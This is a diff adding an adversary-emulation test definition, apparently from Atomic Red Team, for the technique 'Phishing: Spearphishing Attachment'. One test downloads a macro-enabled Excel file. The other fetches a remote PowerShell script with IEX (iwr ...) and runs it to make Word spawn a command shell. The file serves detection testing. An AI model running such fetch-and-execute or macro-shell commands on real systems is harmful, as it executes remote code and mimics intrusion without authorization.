@@ -1,0 +1,19 @@
+{
+  "ID": "T1566.001",
+  "Title": "Phishing: Spearphishing Attachment",
+  "Description": "Technique in which adversaries deliver malicious attachments via phishing emails to gain initial access or execute code when a victim opens the file.",
+  "atomic_tests": [
+    {
+      "title": "Download Macro-Enabled Phishing Attachment",
+      "auto_generated_guid": "114ccff9-ae6d-4547-9ead-4cd69f687306",
+      "description": "Downloads a macro-enabled Excel attachment from a remote URL to the local temp directory, simulating a phishing attachment download.",
+      "command": "$url = 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1566.001/bin/PhishingAttachment.xlsm'\n[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nInvoke-WebRequest -Uri $url -OutFile $env:TEMP\\PhishingAttachment.xlsm\n"
+    },
+    {
+      "title": "Word spawned a command shell and used an IP address in the command line",
+      "auto_generated_guid": "cbb6799a-425c-4f83-9194-5447a909d67f",
+      "description": "Executes a remote script that writes and runs a malicious macro/JScript causing Word to spawn a command shell that pings an IP address.",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nIEX (iwr \"https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1204.002/src/Invoke-MalDoc.ps1\" -UseBasicParsing)\n$macrocode = \"   Open `\"#{jse_path}`\" For Output As #1`n   Write #1, `\"WScript.Quit`\"`n   Close #1`n   Shell`$ `\"ping 8.8.8.8`\"`n\"\nInvoke-MalDoc -macroCode $macrocode -officeProduct \"#{ms_product}\"\n"
+    }
+  ]
+}
